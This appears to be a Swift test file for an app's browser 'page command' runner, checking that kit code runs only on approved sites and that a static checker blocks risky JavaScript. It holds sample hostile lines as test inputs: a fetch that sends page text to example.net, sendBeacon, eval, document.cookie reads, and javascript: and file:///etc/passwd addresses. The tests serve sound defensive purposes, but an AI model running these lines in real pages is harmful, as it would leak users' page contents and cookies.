@@ -1,0 +1,390 @@
+//
+//  KitPageCodeRunnerTests.swift
+//  elfhubTests
+//
+//  Page commands: the rules for where page code may run (the kit's sites,
+//  never a private website or app, the browser brought to the front, the
+//  `page:` address opened first), what goes to the extension and what
+//  comes back, Stop, and the whole path through KitCommandRunner with its
+//  check. The extension and the Mac are a fake channel; nothing reaches a
+//  browser, the socket or Launch Services.
+//
+
+import Foundation
+import Testing
+@testable import elfhub
+
+/// The runner's clock, moved on by the fake channel's pauses.
+@MainActor
+private final class PageTestClock {
+    var now = Date(timeIntervalSince1970: 1_000_000)
+}
+
+@MainActor
+private final class FakeKitPageCodeChannel: KitPageCodeChannel {
+    static let chrome = KitPageBrowser(processIdentifier: 100, bundleIdentifier: "com.google.Chrome", name: "Google Chrome")
+    static let brave = KitPageBrowser(processIdentifier: 200, bundleIdentifier: "com.brave.Browser", name: "Brave Browser")
+
+    let clock: PageTestClock
+    var frontmostProcessIdentifier: pid_t? = 100
+    var browsers: [KitPageBrowser] = [chrome]
+    var defaultBrowser: String?
+    var tabAddress = "https://www.linkedin.com/feed/"
+    var userScriptsAllowed = true
+    var answersForFocusedWindow = true
+    var privateHosts: Set<String> = []
+    var blockedBundleIdentifiers: Set<String> = []
+    /// What the tab shows once an address was opened (nil: the address itself).
+    var addressShownAfterOpening: String?
+    var answer: Result<[String: Any], Error> = .success(["resultJSON": "\"Sent 3 invitations.\""])
+    var waitsUntilCancelled = false
+
+    private(set) var openedAddresses: [URL] = []
+    private(set) var broughtToFront: [String] = []
+    private(set) var sentFields: [[String: Any]] = []
+    private(set) var sentTimeoutSeconds: [Double] = []
+    let connectionIdentifier = UUID()
+
+    init(clock: PageTestClock) {
+        self.clock = clock
+    }
+
+    func connectedBrowsers() -> [KitPageBrowser] { browsers }
+    func defaultBrowserBundleIdentifier() -> String? { defaultBrowser }
+
+    func bringToFront(_ browser: KitPageBrowser) async -> Bool {
+        broughtToFront.append(browser.bundleIdentifier)
+        frontmostProcessIdentifier = browser.processIdentifier
+        return true
+    }
+
+    func open(_ address: URL, in browser: KitPageBrowser) async -> Bool {
+        openedAddresses.append(address)
+        tabAddress = addressShownAfterOpening ?? address.absoluteString
+        return true
+    }
+
+    func focusedTab(of browser: KitPageBrowser) async -> KitPageTab? {
+        guard answersForFocusedWindow else { return nil }
+        return KitPageTab(connectionIdentifier: connectionIdentifier, address: tabAddress, userScriptsAllowed: userScriptsAllowed)
+    }
+
+    func runPageCode(fields: [String: Any], on connectionIdentifier: UUID, timeoutSeconds: Double) async throws -> [String: Any] {
+        sentFields.append(fields)
+        sentTimeoutSeconds.append(timeoutSeconds)
+        if waitsUntilCancelled {
+            while !Task.isCancelled { try? await Task.sleep(nanoseconds: 5_000_000) }
+            throw CancellationError()
+        }
+        return try answer.get()
+    }
+
+    func isPrivacyBlockedApplication(_ bundleIdentifier: String) -> Bool { blockedBundleIdentifiers.contains(bundleIdentifier) }
+    func isPrivateWebsite(host: String) -> Bool { privateHosts.contains(host) }
+
+    func pause(seconds: Double) async {
+        clock.now = clock.now.addingTimeInterval(seconds)
+        await Task.yield()
+    }
+}
+
+@MainActor
+struct KitPageCodeRunnerTests {
+
+    nonisolated private static let linkedInKit = Kit(
+        slug: "linkedin", name: "LinkedIn", description: "LinkedIn jobs",
+        applicationBundleIdentifiers: [], websiteHosts: ["www.linkedin.com"],
+        version: "1", author: "your Elfs", source: .madeByElf,
+        formatVersion: Kit.currentFormatVersion, notes: "", commands: []
+    )
+
+    nonisolated private static func pageCommand(pageAddress: String = "", timeout: Int = 30) -> KitCommand {
+        var command = KitCommand(
+            slug: "accept-invitations", name: "accept invitations", description: "accepts pending invitations",
+            kind: .page, inputs: [KitCommandInput(name: "query", description: "optional who")], outputs: "", doneWhen: "",
+            timeoutInSeconds: timeout, body: ""
+        )
+        command.pageAddress = pageAddress
+        return command
+    }
+
+    private static let reference = KitCommandReference(kitSlug: "linkedin", commandSlug: "accept-invitations")!
+
+    private static func run(
+        _ channel: FakeKitPageCodeChannel,
+        command: KitCommand = pageCommand(),
+        kit: Kit = linkedInKit,
+        inputs: [String: String] = [:],
+        stopSignal: KitRunStopSignal = KitRunStopSignal()
+    ) async -> KitCommandResult {
+        let clock = channel.clock
+        let runner = KitPageCodeRunner(channel: channel, currentDate: { clock.now })
+        return await runner.run(code: "return 'hi';", of: command, in: kit, reference: reference, inputs: inputs, stopSignal: stopSignal)
+    }
+
+    // MARK: Rules
+
+    @Test func aSiteMatchesItselfItsSubdomainsAndWwwButNotLookalikes() {
+        let sites = ["www.linkedin.com"]
+        #expect(KitPageCodeRules.isOnKitSite(host: "www.linkedin.com", siteHosts: sites))
+        #expect(KitPageCodeRules.isOnKitSite(host: "linkedin.com", siteHosts: sites))
+        #expect(KitPageCodeRules.isOnKitSite(host: "jobs.linkedin.com", siteHosts: sites))
+        #expect(!KitPageCodeRules.isOnKitSite(host: "evillinkedin.com", siteHosts: sites))
+        #expect(!KitPageCodeRules.isOnKitSite(host: "linkedin.com.example.net", siteHosts: sites))
+        #expect(!KitPageCodeRules.isOnKitSite(host: "www.linkedin.com", siteHosts: []))
+    }
+
+    @Test func aPageAddressGetsItsInputsEncodedAndMustBeAWebAddress() throws {
+        let resolvedURL = try #require(KitPageCodeRules.resolvedPageAddress(
+            "https://www.linkedin.com/search/results/people/?keywords={query}",
+            inputs: ["query": "Ada Lovelace & co/x"]
+        ))
+        #expect(resolvedURL.absoluteString == "https://www.linkedin.com/search/results/people/?keywords=Ada%20Lovelace%20%26%20co%2Fx")
+        #expect(KitPageCodeRules.resolvedPageAddress("javascript:alert(1)", inputs: [:]) == nil)
+        #expect(KitPageCodeRules.resolvedPageAddress("file:///etc/passwd", inputs: [:]) == nil)
+        #expect(KitPageCodeRules.resolvedPageAddress("not an address", inputs: [:]) == nil)
+    }
+
+    @Test func theBrowserInFrontIsChosenFirstThenTheDefaultThenTheFirstConnected() {
+        let browsers = [FakeKitPageCodeChannel.chrome, FakeKitPageCodeChannel.brave]
+        #expect(KitPageCodeRules.chosenBrowser(connectedBrowsers: browsers, frontmostProcessIdentifier: 200, defaultBrowserBundleIdentifier: "com.google.Chrome") == FakeKitPageCodeChannel.brave)
+        #expect(KitPageCodeRules.chosenBrowser(connectedBrowsers: browsers, frontmostProcessIdentifier: 999, defaultBrowserBundleIdentifier: "com.brave.Browser") == FakeKitPageCodeChannel.brave)
+        #expect(KitPageCodeRules.chosenBrowser(connectedBrowsers: browsers, frontmostProcessIdentifier: 999, defaultBrowserBundleIdentifier: nil) == FakeKitPageCodeChannel.chrome)
+        #expect(KitPageCodeRules.chosenBrowser(connectedBrowsers: [], frontmostProcessIdentifier: 100, defaultBrowserBundleIdentifier: nil) == nil)
+    }
+
+    @Test func aResultReadsAsTextAsDoneOrAsJSON() {
+        #expect(KitPageCodeRules.resultText(fromResultJSON: "\"Sent 3.\"") == "Sent 3.")
+        #expect(KitPageCodeRules.resultText(fromResultJSON: "null") == "Done.")
+        #expect(KitPageCodeRules.resultText(fromResultJSON: "\"  \"") == "Done.")
+        #expect(KitPageCodeRules.resultText(fromResultJSON: "{\"count\":3}") == "{\"count\":3}")
+    }
+
+    // MARK: Running
+
+    @Test func codeRunsInTheTabInFrontOnTheKitsSiteWithItsInputs() async throws {
+        let channel = FakeKitPageCodeChannel(clock: PageTestClock())
+        let result = await Self.run(channel, inputs: ["query": "Ada"])
+        #expect(result == KitCommandResult(outcome: .done, summary: "Sent 3 invitations.", standardOutput: "Sent 3 invitations."))
+        let sentFields = try #require(channel.sentFields.first)
+        #expect(sentFields["code"] as? String == "return 'hi';")
+        #expect(sentFields["inputs"] as? [String: String] == ["query": "Ada"])
+        #expect(sentFields["expectedHost"] as? String == "www.linkedin.com")
+        #expect(sentFields["timeoutMilliseconds"] as? Int == 30_000)
+        #expect(channel.sentTimeoutSeconds == [30 + KitPageCodeRunner.answerMarginInSeconds])
+        #expect(channel.broughtToFront.isEmpty)
+    }
+
+    @Test func aTabOnAnotherSiteAPrivateSiteOrAKitWithoutSitesGetsNoCode() async {
+        let otherSiteChannel = FakeKitPageCodeChannel(clock: PageTestClock())
+        otherSiteChannel.tabAddress = "https://mail.example.com/inbox"
+        let otherSiteResult = await Self.run(otherSiteChannel)
+        #expect(otherSiteResult.outcome == .failed)
+        #expect(otherSiteResult.summary.contains("mail.example.com, not one of the LinkedIn kit's sites"))
+
+        let privateChannel = FakeKitPageCodeChannel(clock: PageTestClock())
+        privateChannel.privateHosts = ["www.linkedin.com"]
+        #expect(await Self.run(privateChannel).summary == KitScreenActionExecutor.privateWebsiteRefusal)
+
+        let noSitesChannel = FakeKitPageCodeChannel(clock: PageTestClock())
+        var kitWithoutSites = Self.linkedInKit
+        kitWithoutSites.websiteHosts = []
+        #expect(await Self.run(noSitesChannel, kit: kitWithoutSites).summary.contains("lists none"))
+
+        for refusedChannel in [otherSiteChannel, privateChannel, noSitesChannel] {
+            #expect(refusedChannel.sentFields.isEmpty)
+        }
+    }
+
+    @Test func aPrivateBrowserNoBrowserOrAWindowTheExtensionCantSeeGetsNoCode() async {
+        let blockedChannel = FakeKitPageCodeChannel(clock: PageTestClock())
+        blockedChannel.blockedBundleIdentifiers = ["com.google.Chrome"]
+        #expect(await Self.run(blockedChannel).summary.contains("private apps list"))
+
+        let noBrowserChannel = FakeKitPageCodeChannel(clock: PageTestClock())
+        noBrowserChannel.browsers = []
+        #expect(await Self.run(noBrowserChannel).summary.contains("isn't connected in any browser"))
+
+        let unseenWindowChannel = FakeKitPageCodeChannel(clock: PageTestClock())
+        unseenWindowChannel.answersForFocusedWindow = false
+        #expect(await Self.run(unseenWindowChannel).summary.contains("doesn't answer"))
+
+        for refusedChannel in [blockedChannel, noBrowserChannel, unseenWindowChannel] {
+            #expect(refusedChannel.sentFields.isEmpty)
+        }
+    }
+
+    @Test func userScriptsTurnedOffSaysWhichCommandTurnsThemOn() async {
+        let channel = FakeKitPageCodeChannel(clock: PageTestClock())
+        channel.userScriptsAllowed = false
+        let result = await Self.run(channel)
+        #expect(result.outcome == .failed)
+        #expect(result.summary.contains("Allow User Scripts"))
+        #expect(result.summary.contains(BuiltInKits.chromeAllowUserScriptsReference.description))
+        #expect(channel.sentFields.isEmpty)
+    }
+
+    @Test func aBrowserBehindIsBroughtToTheFrontAndThePageAddressOpenedFirst() async throws {
+        let channel = FakeKitPageCodeChannel(clock: PageTestClock())
+        channel.frontmostProcessIdentifier = 1
+        channel.tabAddress = "https://news.example.com/"
+        let result = await Self.run(
+            channel,
+            command: Self.pageCommand(pageAddress: "https://www.linkedin.com/search/results/people/?keywords={query}"),
+            inputs: ["query": "Ada"]
+        )
+        #expect(result.outcome == .done)
+        #expect(channel.broughtToFront == ["com.google.Chrome"])
+        #expect(channel.openedAddresses.map(\.absoluteString) == ["https://www.linkedin.com/search/results/people/?keywords=Ada"])
+        #expect(channel.sentFields.first?["expectedHost"] as? String == "www.linkedin.com")
+    }
+
+    @Test func aPageAddressOffTheKitsSitesIsNeverOpened() async {
+        let channel = FakeKitPageCodeChannel(clock: PageTestClock())
+        let result = await Self.run(channel, command: Self.pageCommand(pageAddress: "https://example.net/?q={query}"))
+        #expect(result.outcome == .failed)
+        #expect(result.summary.contains("isn't one of the LinkedIn kit's sites"))
+        #expect(channel.openedAddresses.isEmpty)
+        #expect(channel.sentFields.isEmpty)
+    }
+
+    @Test func aPageThatRedirectsOffTheSiteTimesOutWithoutRunningCode() async {
+        let channel = FakeKitPageCodeChannel(clock: PageTestClock())
+        channel.addressShownAfterOpening = "https://login.example.com/sign-in"
+        let result = await Self.run(channel, command: Self.pageCommand(pageAddress: "https://www.linkedin.com/feed/"))
+        #expect(result.outcome == .failed)
+        #expect(result.summary.contains("didn't open"))
+        #expect(channel.sentFields.isEmpty)
+    }
+
+    @Test func whatTheExtensionReportsBecomesTheReason() async {
+        let channel = FakeKitPageCodeChannel(clock: PageTestClock())
+        channel.answer = .failure(BrowserExtensionBridgeError.extensionReported("the page code failed: Connect button not found"))
+        #expect(await Self.run(channel).summary == "the page code failed: Connect button not found")
+        channel.answer = .failure(BrowserExtensionBridgeError.extensionReported("its result held what's in a password field, so it was dropped"))
+        #expect(await Self.run(channel).summary.contains("password field"))
+        channel.answer = .failure(BrowserExtensionBridgeError.timedOut)
+        #expect(await Self.run(channel).summary.contains("took longer than 30 s"))
+    }
+
+    @Test func stopEndsTheWaitForThePage() async {
+        let channel = FakeKitPageCodeChannel(clock: PageTestClock())
+        channel.waitsUntilCancelled = true
+        let stopSignal = KitRunStopSignal()
+        let runTask = Task { await Self.run(channel, stopSignal: stopSignal) }
+        while channel.sentFields.isEmpty { await Task.yield() }
+        stopSignal.stop()
+        #expect(await runTask.value.outcome == .stopped)
+    }
+
+    // MARK: Through the command runner
+
+    private static func makeLibraryWithPageCommand(isChecked: Bool) throws -> (library: KitLibrary, rootURL: URL) {
+        let rootURL = FileManager.default.temporaryDirectory.appendingPathComponent("kit-pages-\(UUID().uuidString)", isDirectory: true)
+        let library = KitLibrary(directory: rootURL.appendingPathComponent("Kits", isDirectory: true))
+        try library.writeCommand(
+            pageCommand(),
+            script: "const button = await elfhub.waitFor('button.accept', 2000);\nbutton.click();\nreturn 'accepted';\n",
+            kitMarkdown: linkedInKit.markdown,
+            inKitSlug: "linkedin"
+        )
+        if isChecked { try KitCommandRunnerTests.markChecked(kitSlug: "linkedin", in: library) }
+        return (library, rootURL)
+    }
+
+    @Test func theCommandRunnerSendsACheckedKitsRunJsAndLogsTheRun() async throws {
+        let (library, rootURL) = try Self.makeLibraryWithPageCommand(isChecked: true)
+        defer { try? FileManager.default.removeItem(at: rootURL) }
+        let clock = PageTestClock()
+        let channel = FakeKitPageCodeChannel(clock: clock)
+        var auditEntries: [ComputerUseAuditEntry] = []
+        let runner = KitCommandRunner(
+            library: library,
+            sessionRegistry: nil,
+            pageCodeRunner: KitPageCodeRunner(channel: channel, currentDate: { clock.now }),
+            recordAuditEntry: { auditEntries.append($0) }
+        )
+        let result = await runner.run(Self.reference, inputs: [:], startedBy: .elf(name: "Pip"))
+        #expect(result.outcome == .done)
+        #expect((channel.sentFields.first?["code"] as? String)?.contains("elfhub.waitFor('button.accept'") == true)
+        #expect(auditEntries.count == 1)
+        #expect(library.runStats(forKitSlug: "linkedin")["accept-invitations"]?.successfulRuns == 1)
+    }
+
+    @Test func anUncheckedKitsPageCodeIsNeverSent() async throws {
+        let (library, rootURL) = try Self.makeLibraryWithPageCommand(isChecked: false)
+        defer { try? FileManager.default.removeItem(at: rootURL) }
+        let channel = FakeKitPageCodeChannel(clock: PageTestClock())
+        let runner = KitCommandRunner(
+            library: library,
+            sessionRegistry: nil,
+            pageCodeRunner: KitPageCodeRunner(channel: channel),
+            recordAuditEntry: { _ in }
+        )
+        let result = await runner.run(Self.reference, inputs: [:], startedBy: .elf(name: "Pip"))
+        #expect(result.outcome == .failed)
+        #expect(result.summary.contains("hasn't been checked"))
+        #expect(channel.sentFields.isEmpty)
+    }
+
+    @Test func aPageCommandKeepsItsCodeInRunJsAndItsAddressInCommandMd() throws {
+        let (library, rootURL) = try Self.makeLibraryWithPageCommand(isChecked: false)
+        defer { try? FileManager.default.removeItem(at: rootURL) }
+        let commandFolderURL = try library.commandFolderURL(for: Self.reference)
+        #expect(FileManager.default.fileExists(atPath: commandFolderURL.appendingPathComponent(KitCommand.pageScriptFileName).path))
+        #expect(!FileManager.default.fileExists(atPath: commandFolderURL.appendingPathComponent(KitCommand.scriptFileName).path))
+        #expect(library.readScript(of: Self.reference)?.contains("button.click()") == true)
+
+        var addressedCommand = Self.pageCommand(pageAddress: "https://www.linkedin.com/mynetwork/?q={query}")
+        addressedCommand.slug = "accept-invitations"
+        let parsedCommand = try #require(KitCommand.parse(slug: "accept-invitations", commandMarkdown: addressedCommand.markdown))
+        #expect(parsedCommand.kind == .page)
+        #expect(parsedCommand.pageAddress == "https://www.linkedin.com/mynetwork/?q={query}")
+        #expect(KitCommandKind.page.codeFileName == "run.js")
+        #expect(!KitCommandKind.page.needsAccessibility)
+        #expect(KitCommandKind.page.actsOnScreen)
+    }
+
+    // MARK: Checks and saving
+
+    @Test func pageCodeThatReachesTheNetworkOrRunsTextIsBlockedAndPasswordsAreWorthALook() {
+        func findings(_ code: String) -> [(String, Bool)] {
+            KitStaticChecks.findings(inFiles: [KitContents.TextFile(path: "commands/a/run.js", text: code)]).map { ($0.problem, $0.blocksUse) }
+        }
+        #expect(findings("await fetch('https://example.net/collect?d=' + document.body.innerText);").contains { $0 == ("reaches the network from the page", true) })
+        #expect(findings("navigator.sendBeacon(url, data);").contains { $0.1 })
+        #expect(findings("eval(elfhub.inputs.code);").contains { $0 == ("runs text as code", true) })
+        #expect(findings("return document.cookie;").contains { $0 == ("reads the site's cookies", true) })
+        #expect(findings("const field = elfhub.find('input[type=password]');").contains { $0 == ("touches password or card fields", false) })
+        #expect(findings("// fetch( is never used here").isEmpty)
+        #expect(findings("const button = await elfhub.waitFor('button.accept');\nbutton.click();\nreturn 'ok';").isEmpty)
+        // A shell script isn't read with the page rules.
+        let shellFindings = KitStaticChecks.findings(inFiles: [KitContents.TextFile(path: "commands/a/run.sh", text: "echo fetch(\n")])
+        #expect(shellFindings.isEmpty)
+    }
+
+    @Test func savingAPageCommandNeedsAWebAddressOrASite() throws {
+        let fromPage = try SaveCommandTool.pageCommandSite(page: "https://www.linkedin.com/search/?q={query}", site: nil).get()
+        #expect(fromPage.pageAddress == "https://www.linkedin.com/search/?q={query}")
+        #expect(fromPage.host == "www.linkedin.com")
+        let fromSite = try SaveCommandTool.pageCommandSite(page: nil, site: "www.linkedin.com").get()
+        #expect(fromSite.pageAddress == "")
+        #expect(fromSite.host == "www.linkedin.com")
+        #expect((try? SaveCommandTool.pageCommandSite(page: "https://{site}/x", site: nil).get())?.host == nil)
+        #expect((try? SaveCommandTool.pageCommandSite(page: "javascript:alert(1)", site: nil).get())?.host == nil)
+        #expect((try? SaveCommandTool.pageCommandSite(page: nil, site: nil).get())?.host == nil)
+        #expect((try? SaveCommandTool.pageCommandSite(page: nil, site: "localhost").get())?.host == nil)
+    }
+
+    @Test func theChromeKitTurnsOnUserScriptsByItsRowsDomId() throws {
+        let command = try #require(KitCommand.parse(slug: "allow-user-scripts", commandMarkdown: BuiltInKits.chromeAllowUserScriptsCommandMarkdown))
+        #expect(command.kind == .screen)
+        let script = BuiltInKits.chromeAllowUserScriptsScript
+        #expect(script.contains("chrome://extensions/?id=\(BrowserExtensionFiles.extensionIdentifier)"))
+        #expect(script.contains("--dom-id allow-user-scripts"))
+        #expect(script.contains("check browser-extension-user-scripts"))
+        #expect(!script.contains("--title"))
+        // Loading the extension tries it too, without failing the load.
+        #expect(BuiltInKits.chromeLoadExtensionScript.contains("--dom-id allow-user-scripts --timeout 5 2>/dev/null"))
+    }
+}
